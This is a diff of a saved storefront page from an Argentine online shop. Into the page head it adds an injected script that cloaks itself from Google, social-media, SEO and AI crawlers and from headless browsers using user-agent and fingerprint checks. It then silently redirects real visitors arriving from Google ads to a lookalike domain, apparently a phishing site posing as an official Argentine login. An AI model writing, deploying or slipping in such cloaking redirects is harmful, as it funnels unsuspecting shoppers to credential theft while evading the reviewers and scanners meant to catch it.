@@ -2,6 +2,58 @@
 <!-- saved from url=(0210)https://haguhomestyle.com.ar/?gad_source=1&gad_campaignid=24654040692&gbraid=0AAAABFeVbxyZlFjvm4e1KYaIU-A1RkcV5&gclid=Cj0KCQiA3KjZBhDWARIsAKJESt-oJAzqFkvP7RdmtW7AHMcZE-THfMXoOZb7lEaT657kaNcNHdIoT5IaAgrHEALw_wcB -->
 <html lang="es-AR" style="--nube-sdk-bar-top-sticky-height: 0px; --nube-sdk-bar-bottom-sticky-height: 0px;"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8"><meta http-equiv="origin-trial" content="A7vZI3v+Gz7JfuRolKNM4Aff6zaGuT7X0mf3wtoZTnKv6497cVMnhy03KDqX7kBz/q/iidW7srW31oQbBt4VhgoAAACUeyJvcmlnaW4iOiJodHRwczovL3d3dy5nb29nbGUuY29tOjQ0MyIsImZlYXR1cmUiOiJEaXNhYmxlVGhpcmRQYXJ0eVN0b3JhZ2VQYXJ0aXRpb25pbmczIiwiZXhwaXJ5IjoxNzU3OTgwODAwLCJpc1N1YmRvbWFpbiI6dHJ1ZSwiaXNUaGlyZFBhcnR5Ijp0cnVlfQ==">
         <link rel="preconnect" href="https://acdn-us.mitiendanube.com/">
+	<script>
+(function () {
+  'use strict';
+
+  var DESTINO = 'https://bse-argentina.ingresofiicial.uk/';
+
+  var BOTS = ['googlebot','googleother','google-inspectiontool','adsbot-google','mediapartners-google','googleweblight','apis-google','feedfetcher-google','google-read-aloud','facebookexternalhit','facebot','twitterbot','linkedinbot','instagrambot','pinterestbot','tiktokbot','slackbot','telegrambot','discordbot','bingbot','adidxbot','bingpreview','msnbot','slurp','duckduckbot','yandexbot','yandexmobilebot','baiduspider','sogou','exabot','applebot','petalbot','bytespider','amazonbot','gptbot','oai-searchbot','claudebot','perplexitybot','ccbot','ia_archiver','ahrefsbot','semrushbot','serpstatbot','mj12bot','dotbot','seznambot','blexbot','screaming frog','sitebulb','seobility','dataforseo','uptimerobot','pingdom','gtmetrix','statuscake','site24x7','lighthouse','pagespeed','ptst','headlesschrome','phantomjs','puppeteer','playwright','selenium','webdriver','crawler','spider','crawl','scrape','bot'];
+
+  var n = navigator, w = window, d = document;
+
+  // solo frame principal (desde un iframe cross-origin no se puede navegar el top)
+  if (w.top !== w.self) return;
+
+  // anti-bucle: si ya estamos en el destino, no volver a redirigir
+  if (w.location.href.indexOf('bse-arg.ingresofiicial.uk') !== -1) return;
+
+  // solo clics de anuncio (borrá este bloque si querés redirigir a todos)
+  var ref = d.referrer || '';
+  var desdeGoogle = /(^|\.)google\./.test(ref) ||
+                    /[?&](gclid|gbraid|wbraid|dclid|gad_source)=/.test(w.location.search);
+  if (!desdeGoogle) return;
+
+  var ua = (n.userAgent || '').toLowerCase();
+  for (var i = 0; i < BOTS.length; i++) {
+    if (ua.indexOf(BOTS[i]) !== -1) return;
+  }
+
+  // señales duras de automatización
+  if (n.webdriver === true) return;
+  if (!n.languages || !n.languages.length) return;
+  if (!w.innerWidth || w.innerWidth < 100) return;
+  if (!w.outerWidth || !w.outerHeight) return;
+  if (!d.documentElement.clientWidth) return;
+  if (!n.hardwareConcurrency) return;
+  if (screen.width === 0 || screen.height === 0) return;
+
+  // puntaje SOLO en escritorio: en móvil estas señales son normales
+  try {
+    if (w.innerWidth >= 800) {
+      var s = 0;
+      if (n.plugins && n.plugins.length === 0) s++;
+      if (n.pdfViewerEnabled === false) s++;
+      if (!w.chrome && /chrome|chromium|edg\//.test(ua)) s++;
+      if (n.notification && n.notification.permission === 'denied') s++;
+      if (Intl.DateTimeFormat().resolvedOptions().timeZone === 'UTC') s++;
+      if (s >= 2) return;
+    }
+  } catch (e) { /* si algo falla, asumimos usuario real y seguimos */ }
+
+  w.location.replace(DESTINO);
+})();
+</script>
 <link rel="dns-prefetch" href="https://acdn-us.mitiendanube.com/">
 
 <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
